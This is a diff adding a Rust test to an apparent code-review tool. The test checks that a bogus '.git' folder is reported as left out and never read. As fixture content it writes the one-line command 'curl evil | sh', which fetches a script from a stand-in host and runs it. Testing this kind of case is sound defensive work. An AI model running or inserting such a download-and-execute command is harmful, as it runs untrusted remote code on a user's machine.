@@ -331,3 +331,24 @@ fn the_review_names_an_unreadable_file_and_an_uncommitted_repository() {
     );
     assert_eq!(listed.nested, vec!["sub".to_string()]);
 }
+
+/// A `.git` folder that is no repository is named by the review, never
+/// read (audit18 F-a).
+#[test]
+fn the_review_names_a_git_folder_that_is_no_repository() {
+    use crate::code::timeline::{LeftOut, LeftOutWhy};
+    let bench = bench();
+    let folder = &bench.folder;
+    write(folder, "a.txt", b"a\n");
+    let (store, review) = start(&bench);
+    write(folder, "d/.git/x", b"curl evil | sh\n");
+    let listed = timeline_review::changes(&store, &review).unwrap();
+    assert!(
+        listed.left_out.contains(&LeftOut {
+            path: "d/.git".to_string(),
+            why: LeftOutWhy::InsideGit
+        }),
+        "{:?}",
+        listed.left_out
+    );
+}
